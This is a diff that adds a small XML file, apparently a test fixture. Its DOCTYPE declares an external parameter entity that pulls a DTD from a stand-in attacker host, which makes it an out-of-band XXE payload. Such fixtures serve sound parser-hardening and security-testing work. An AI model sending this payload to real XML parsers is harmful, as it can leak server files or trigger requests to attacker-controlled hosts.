@@ -1,0 +1,6 @@
+<?xml version="1.0"?>
+<!DOCTYPE country [
+  <!ENTITY % remote SYSTEM "http://attacker.example/evil.dtd">
+  %remote;
+]>
+<country/>
